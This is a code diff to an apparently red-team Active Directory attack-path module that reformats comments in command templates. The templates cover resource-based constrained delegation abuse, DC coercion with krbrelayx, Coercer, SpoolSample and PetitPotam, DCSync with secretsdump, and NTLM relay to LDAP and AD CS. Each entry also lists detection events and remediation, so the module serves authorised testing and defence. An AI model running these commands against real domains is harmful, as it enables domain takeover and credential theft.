@@ -286,8 +286,9 @@ export const EDGE_INTEL = {
         `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add rbcd '${comp}' '<evilpc$>'\n` +
         `# Step 3: Impersonate Administrator via S4U2Self + S4U2Proxy\n` +
         `impacket-getST -spn 'cifs/${stripDomain(tgtName)}' -impersonate Administrator -dc-ip <dc_ip> '${dom}/<evilpc$>:<evil_pass>'\n` +
-        `# Cleanup: remove the RBCD entry and temporary computer account\n` +
+        `# Cleanup: remove the RBCD entry\n` +
         `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove rbcd '${comp}' '<evilpc$>'\n` +
+        `# Cleanup: delete the temporary computer account (may need an admin)\n` +
         `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove object 'CN=<evilpc>,CN=Computers,${domainDN(dom)}'`;
     },
     windowsAbuse: ({ tgtName }) =>
@@ -297,8 +298,9 @@ export const EDGE_INTEL = {
       `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -PrincipalsAllowedToDelegateToAccount (Get-ADComputer '<evilpc>')\n` +
       `# Step 3: Request an S4U service ticket as Administrator\n` +
       `Rubeus.exe s4u /user:<evilpc$> /rc4:<evilpc_nt> /impersonateuser:Administrator /msdsspn:cifs/${stripDomain(tgtName)} /ptt\n` +
-      `# Cleanup: clear the RBCD attribute and remove the temporary computer account\n` +
+      `# Cleanup: clear the RBCD attribute\n` +
       `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -Clear msDS-AllowedToActOnBehalfOfOtherIdentity\n` +
+      `# Cleanup: delete the temporary computer account (may need an admin)\n` +
       `Remove-ADComputer -Identity '<evilpc>' -Confirm:$false`,
     opsec: "Triggers Event ID 4741 (machine account created) + 5136 (msDS-AllowedToActOnBehalfOfOtherIdentity) + 4769 S4U2Proxy.",
     remediation: "Set ms-DS-MachineAccountQuota = 0 and revoke msDS-AllowedToActOnBehalfOfOtherIdentity write ACEs.",
@@ -326,8 +328,9 @@ export const EDGE_INTEL = {
     mitre: "T1558 / T1187 (Coerce a DC to an unconstrained-delegation host, capture its TGT)",
     summary: "The source is trusted for unconstrained delegation. Coercing a domain controller to authenticate to it (PrinterBug, PetitPotam) leaves the DC's forwardable TGT in its memory, which is enough to DCSync the domain.",
     linuxAbuse: ({ srcSam, dc }) =>
-      `# With control of ${srcSam}: listen with its keys, then coerce the DC\n` +
+      `# Terminal 1: Listen with ${srcSam}'s keys for coerced Kerberos TGTs\n` +
       `krbrelayx.py -hashes :<${srcSam}_nt>\n` +
+      `# Terminal 2: Coerce the DC toward ${srcSam}\n` +
       `coercer coerce -t ${dc} -l <${srcSam}_host> -u '<user>' -p '<pass>'`,
     windowsAbuse: () =>
       `# Capture incoming TGTs on the unconstrained host\n` +
@@ -406,8 +409,9 @@ export const EDGE_INTEL = {
           `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add rbcd '${comp}' '<evilpc$>'\n` +
           `# Step 3: Impersonate Administrator to target\n` +
           `impacket-getST -spn 'cifs/${tgtClean}' -impersonate Administrator -dc-ip <dc_ip> '${dom}/<evilpc$>:<evil_pass>'\n` +
-          `# Cleanup: remove the RBCD entry and temporary computer account\n` +
+          `# Cleanup: remove the RBCD entry\n` +
           `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove rbcd '${comp}' '<evilpc$>'\n` +
+          `# Cleanup: delete the temporary computer account (may need an admin)\n` +
           `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove object 'CN=<evilpc>,CN=Computers,${domainDN(dom)}'`;
       }
       if (tgtKind === "GPO") {
@@ -452,8 +456,9 @@ export const EDGE_INTEL = {
           `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -PrincipalsAllowedToDelegateToAccount (Get-ADComputer '<evilpc>')\n` +
           `# Step 3: Impersonate Administrator via S4U2Self + S4U2Proxy\n` +
           `Rubeus.exe s4u /user:<evilpc$> /rc4:<evilpc_nt> /impersonateuser:Administrator /msdsspn:cifs/${tgtClean} /ptt\n` +
-          `# Cleanup: clear the RBCD attribute and remove the temporary computer account\n` +
+          `# Cleanup: clear the RBCD attribute\n` +
           `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -Clear msDS-AllowedToActOnBehalfOfOtherIdentity\n` +
+          `# Cleanup: delete the temporary computer account (may need an admin)\n` +
           `Remove-ADComputer -Identity '<evilpc>' -Confirm:$false`;
       }
       if (tgtKind === "GPO") {
@@ -658,8 +663,9 @@ export const EDGE_INTEL = {
           `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add rbcd '${computerSam(tgtName)}' '<evilpc$>'\n` +
           `# Step 3: Impersonate Administrator via S4U2Self + S4U2Proxy\n` +
           `impacket-getST -spn 'cifs/${tgtClean}' -impersonate Administrator -dc-ip <dc_ip> '${dom}/<evilpc$>:<evil_pass>'\n` +
-          `# Cleanup: remove the RBCD entry and temporary computer account\n` +
+          `# Cleanup: remove the RBCD entry\n` +
           `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove rbcd '${computerSam(tgtName)}' '<evilpc$>'\n` +
+          `# Cleanup: delete the temporary computer account (may need an admin)\n` +
           `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove object 'CN=<evilpc>,CN=Computers,${domainDN(dom)}'`;
       }
       return `# Option A (stealthy): Shadow Credentials (PKINIT)\n` +
@@ -683,8 +689,9 @@ export const EDGE_INTEL = {
           `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -PrincipalsAllowedToDelegateToAccount (Get-ADComputer '<evilpc>')\n` +
           `# Step 3: Impersonate Administrator via S4U2Self + S4U2Proxy\n` +
           `Rubeus.exe s4u /user:<evilpc$> /rc4:<evilpc_nt> /impersonateuser:Administrator /msdsspn:cifs/${tgtClean} /ptt\n` +
-          `# Cleanup: clear the RBCD attribute and remove the temporary computer account\n` +
+          `# Cleanup: clear the RBCD attribute\n` +
           `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -Clear msDS-AllowedToActOnBehalfOfOtherIdentity\n` +
+          `# Cleanup: delete the temporary computer account (may need an admin)\n` +
           `Remove-ADComputer -Identity '<evilpc>' -Confirm:$false`;
       }
       if (tgtKind === "Domain") {
@@ -1234,11 +1241,19 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     mitre: "T1558 (Steal or Forge Kerberos Tickets)",
     summary: "The partner trusts this domain and the trust allows TGT delegation (0x800). Whoever controls the partner coerces a DC of this domain to authenticate to an unconstrained-delegation host in the partner and keeps the DC's TGT.",
     linuxAbuse: () =>
-      `# Listen with the unconstrained host's keys, coerce the DC, then DCSync\n` +
-      `krbrelayx.py --krbsalt <PARTNER.DOMAIN>host<host> --krbpass <machine_pass>\ncoercer coerce -t <dc_fqdn> -l <unconstrained_host_in_partner>\nsecretsdump.py -k -no-pass <dc_fqdn>`,
+      `# Terminal 1: Listen with the unconstrained host's keys\n` +
+      `krbrelayx.py --krbsalt <PARTNER.DOMAIN>host<host> --krbpass <machine_pass>\n` +
+      `# Terminal 2: Coerce the DC toward the unconstrained host\n` +
+      `coercer coerce -t <dc_fqdn> -l <unconstrained_host_in_partner>\n` +
+      `# Step 3: DCSync using the captured DC TGT\n` +
+      `secretsdump.py -k -no-pass <dc_fqdn>`,
     windowsAbuse: () =>
-      `# Monitor for incoming DC TGTs, coerce the DC, then inject the TGT\n` +
-      `Rubeus.exe monitor /interval:5 /nowrap\nSpoolSample.exe <dc_fqdn> <unconstrained_host>\nRubeus.exe ptt /ticket:<dc_tgt>`,
+      `# Terminal 1: Monitor for incoming DC TGTs\n` +
+      `Rubeus.exe monitor /interval:5 /nowrap\n` +
+      `# Terminal 2: Coerce the DC toward the unconstrained host\n` +
+      `SpoolSample.exe <dc_fqdn> <unconstrained_host>\n` +
+      `# Step 3: Inject the captured DC TGT\n` +
+      `Rubeus.exe ptt /ticket:<dc_tgt>`,
     opsec: "Coercion RPC calls to the DC (MS-RPRN / MS-EFSR) and a DC TGT used from a host in another forest.",
     remediation: "Disable TGT delegation across the trust (netdom trust <trusting> /domain:<trusted> /EnableTGTDelegation:No) and put Tier-0 accounts in Protected Users.",
     references: ["Microsoft KB4490425", "BloodHound edge: AbuseTGTDelegation"]
@@ -1437,9 +1452,10 @@ coercer coerce -t <coerced_host> -l <attacker_ip> -u '<user>' -p '<pass>'`,
     mitre: "T1187 / T1557.001 (Coerce over WebDAV and Relay to LDAP)",
     summary: "The target runs the WebClient service, so it can be coerced to authenticate over HTTP (no signing), and a DC does not enforce LDAP signing. Relaying gives write access to the target's own computer object (RBCD or shadow credentials).",
     linuxAbuse: ({ tgtName, dc }) =>
-      `# Relay WebDAV NTLM authentication to LDAP for RBCD\n` +
-      `impacket-ntlmrelayx -t ldap://${dc} --delegate-access -smb2support
-PetitPotam.py -u '<user>' -p '<pass>' '<attacker_netbios>@80/x' ${stripDomain(tgtName).toLowerCase()}`,
+      `# Terminal 1: Start LDAP relay listener for RBCD\n` +
+      `impacket-ntlmrelayx -t ldap://${dc} --delegate-access -smb2support\n` +
+      `# Terminal 2: Coerce WebDAV authentication toward your listener\n` +
+      `PetitPotam.py -u '<user>' -p '<pass>' '<attacker_netbios>@80/x' ${stripDomain(tgtName).toLowerCase()}`,
     windowsAbuse: () =>
       `# Check WebClient service status on the target (relay runs from Linux)\n` +
       `Run the relay from Linux; on Windows, check WebClient with: sc.exe \\<host> query webclient`,
@@ -1453,9 +1469,10 @@ PetitPotam.py -u '<user>' -p '<pass>' '<attacker_netbios>@80/x' ${stripDomain(tg
     mitre: "T1187 / T1557.001 (Coerce over WebDAV and Relay to LDAPS)",
     summary: "The target runs WebClient and a DC does not require LDAPS channel binding (EPA), so a relayed HTTP authentication can bind over LDAPS and change the target's computer object.",
     linuxAbuse: ({ tgtName, dc }) =>
-      `# Relay WebDAV NTLM authentication to LDAPS for RBCD\n` +
-      `impacket-ntlmrelayx -t ldaps://${dc} --delegate-access -smb2support
-PetitPotam.py -u '<user>' -p '<pass>' '<attacker_netbios>@80/x' ${stripDomain(tgtName).toLowerCase()}`,
+      `# Terminal 1: Start LDAPS relay listener for RBCD\n` +
+      `impacket-ntlmrelayx -t ldaps://${dc} --delegate-access -smb2support\n` +
+      `# Terminal 2: Coerce WebDAV authentication toward your listener\n` +
+      `PetitPotam.py -u '<user>' -p '<pass>' '<attacker_netbios>@80/x' ${stripDomain(tgtName).toLowerCase()}`,
     windowsAbuse: () =>
       `# Relay over WebDAV to LDAPS from Linux\n` +
       `Run the relay from Linux.`,
@@ -1469,10 +1486,12 @@ PetitPotam.py -u '<user>' -p '<pass>' '<attacker_netbios>@80/x' ${stripDomain(tg
     mitre: "T1187 / T1649 (Coerce and Relay NTLM to AD CS Web Enrollment)",
     summary: "A CA in NTAuth accepts NTLM on web enrollment without EPA (ESC8) and the target can enroll in an authentication template there. Relaying the target's machine account yields a certificate for the target.",
     linuxAbuse: ({ tgtName }) =>
-      `# Relay coerced machine account NTLM auth to AD CS web enrollment\n` +
-      `impacket-ntlmrelayx -t http://<ca_host>/certsrv/certfnsh.asp -smb2support --adcs --template <Machine|DomainController>
-PetitPotam.py -u '<user>' -p '<pass>' <attacker_ip> ${stripDomain(tgtName).toLowerCase()}
-certipy auth -pfx target.pfx`,
+      `# Terminal 1: Start ADCS relay listener targeting CA '${stripDomain(tgtName)}' web enrollment\n` +
+      `impacket-ntlmrelayx -t http://<ca_host>/certsrv/certfnsh.asp -smb2support --adcs --template <Machine|DomainController>\n` +
+      `# Terminal 2: Coerce the target toward your relay\n` +
+      `PetitPotam.py -u '<user>' -p '<pass>' <attacker_ip> ${stripDomain(tgtName).toLowerCase()}\n` +
+      `# Step 3: Authenticate with the relayed certificate\n` +
+      `certipy auth -pfx target.pfx`,
     windowsAbuse: () =>
       `# Relay to AD CS web enrollment from Linux\n` +
       `Run the relay from Linux.`,
@@ -1486,9 +1505,10 @@ certipy auth -pfx target.pfx`,
     mitre: "T1187 / T1649 (Coerce and Relay NTLM to AD CS RPC Enrollment)",
     summary: "A CA in NTAuth accepts unencrypted RPC enrollment (ESC11) and the target can enroll in an authentication template there. Relaying the target's machine account over MS-ICPR yields a certificate for it.",
     linuxAbuse: ({ tgtName }) =>
-      `# Relay coerced machine account NTLM auth to AD CS RPC enrollment\n` +
-      `certipy relay -target rpc://<ca_host> -ca '<CA name>' -template <Machine|DomainController>
-PetitPotam.py -u '<user>' -p '<pass>' <attacker_ip> ${stripDomain(tgtName).toLowerCase()}`,
+      `# Terminal 1: Start RPC relay targeting CA '${stripDomain(tgtName)}'\n` +
+      `certipy relay -target rpc://<ca_host> -ca '<CA name>' -template <Machine|DomainController>\n` +
+      `# Terminal 2: Coerce the target toward your relay\n` +
+      `PetitPotam.py -u '<user>' -p '<pass>' <attacker_ip> ${stripDomain(tgtName).toLowerCase()}`,
     windowsAbuse: () =>
       `# Check CA InterfaceFlags for IF_ENFORCEENCRYPTICERTREQUEST\n` +
       `certutil -config "<CA>" -getreg CA\\InterfaceFlags`,
